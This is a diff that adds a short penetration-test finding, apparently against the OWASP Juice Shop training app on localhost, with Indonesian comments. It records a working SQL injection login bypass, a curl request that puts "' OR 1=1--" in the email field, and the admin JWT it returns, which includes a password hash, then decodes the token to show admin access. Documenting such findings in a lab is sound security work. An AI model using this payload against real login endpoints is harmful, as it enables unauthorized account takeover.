@@ -1,0 +1,13 @@
+# F-001 SQLi login bypass — 2026-12-04T19:55:33+07:00
+$ curl -s -X POST http://127.0.0.1:3001/rest/user/login -H 'Content-Type: application/json' -d '{"email":"'\'' OR 1=1--","password":"x"}'
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0wNCAxMjo1NToyNi4zMzUgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0wNCAxMjo1NToyNi4zMzUgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTYzODg5MzR9.WYko4FFwetJy5aXN4I351SAiuof3V0Rjz30uM-_df0p6ePIA8az7gd4m5dTqk3j-hZ7_9d4zxCSsCp78vZFv8npDYe56JavtI2LDetJOxHkBTkX3vrOq9OjRIpEvB07ctkecVsMdBYXOqqcjdMgEfAJ7hJOz22Qn9FG8PfIwBo8","bid":1,"umail":"admin@juice-sh.op"}}
+
+# Kontrol: kredensial salah tanpa payload
+Invalid email or password.
+
+# Payload JWT (didecode) -> login sebagai user id=1, role admin
+{
+ "id": 1,
+ "email": "admin@juice-sh.op",
+ "role": "admin"
+}
